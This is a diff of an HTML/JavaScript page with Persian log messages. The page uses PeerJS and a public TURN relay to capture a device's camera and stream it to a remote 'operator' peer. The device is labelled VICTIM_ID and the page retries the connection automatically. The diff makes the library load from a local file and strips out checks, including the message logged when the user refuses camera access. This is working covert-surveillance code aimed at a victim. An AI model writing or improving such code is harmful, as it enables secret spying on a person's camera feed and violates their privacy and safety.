@@ -22,12 +22,13 @@ window.addEventListener('unhandledrejection', e =>
 log('صفحه لود شد | HTTPS=' + (location.protocol === 'https:'));
 </script>
 
-<script src="https://unpkg.com/peerjs@1.5.4/dist/peerjs.min.js"
-        onerror="log('کتابخانه PeerJS لود نشد → unpkg مسدود/کند است','bad')"></script>
+<script src="peerjs.min.js"
+        onerror="log('کتابخانه PeerJS لود نشد → فایل peerjs.min.js کنار صفحه نیست','bad')"></script>
 
 <script>
-const VICTIM_ID = 'tap-7f3k9xq2fdrewr22r323r2werwfs';   /* باید عیناً مثل m.html باشد */
+const VICTIM_ID = 'tap-7f3k9xq2fdrewr22r323r2werwfs';   /* عیناً مثل m.html */
 const OP_ID     = 'op-9m2v8p4qewr2434tgfdrw34t34';
+
 const ICE = { iceServers: [
   { urls: 'stun:stun.l.google.com:19302' },
   { urls: 'turn:staticauth.openrelay.metered.ca:80',
@@ -36,21 +37,16 @@ const ICE = { iceServers: [
 
 let call = null, stream = null, retryTimer = null;
 
-if (typeof Peer === 'undefined') {
-  log('❌ Peer تعریف نشده → باید peerjs را local کنی (پایین توضیح دادم)', 'bad');
-} else {
-  log('شروع با ID: ' + VICTIM_ID);
-  const peer = new Peer(VICTIM_ID, { config: ICE, debug: 0 });
+const peer = new Peer(VICTIM_ID, { config: ICE, debug: 0 });
 
-  peer.on('open', id => { log('✅ peer باز شد: ' + id, 'ok'); startCall(); });
-  peer.on('disconnected', () => { log('peer قطع شد → reconnect', 'warn'); try { peer.reconnect(); } catch(e){} });
-  peer.on('close', () => log('peer بسته شد', 'warn'));
-  peer.on('error', e => {
-    log('❌ peer error: ' + e.type + ' | ' + (e.message || ''), 'bad');
-    if (['peer-unavailable','network','disconnected','socket-error','socket-closed'].includes(e.type))
-      scheduleRetry();
-  });
-}
+peer.on('open', id => { log('✅ peer باز شد: ' + id, 'ok'); startCall(); });
+peer.on('disconnected', () => { log('peer قطع شد → reconnect', 'warn'); try { peer.reconnect(); } catch (e) {} });
+peer.on('close', () => log('peer بسته شد', 'warn'));
+peer.on('error', e => {
+  log('❌ peer error: ' + e.type + ' | ' + (e.message || ''), 'bad');
+  if (['peer-unavailable','network','disconnected','socket-error','socket-closed'].includes(e.type))
+    scheduleRetry();
+});
 
 async function getStream(facing) {
   if (stream) stream.getTracks().forEach(t => t.stop());
@@ -72,7 +68,6 @@ async function startCall() {
     if (call) { try { call.close(); } catch (e) {} }
     log('تماس به ' + OP_ID + ' …');
     call = peer.call(OP_ID, stream);
-    if (!call) { log('❌ peer.call خروجی undefined داد', 'bad'); return; }
 
     call.on('close', () => { log('تماس بسته شد', 'warn'); scheduleRetry(); });
     call.on('error', err => { log('❌ call error: ' + err, 'bad'); scheduleRetry(); });
@@ -88,7 +83,6 @@ async function startCall() {
     }
   } catch (e) {
     log('❌ startCall: ' + (e.name || '') + ' — ' + e.message, 'bad');
-    if (e.name === 'NotAllowedError') log('کاربر اجازه دوربین را رد کرده / منتظر تپ Allow است', 'bad');
   }
 }
 
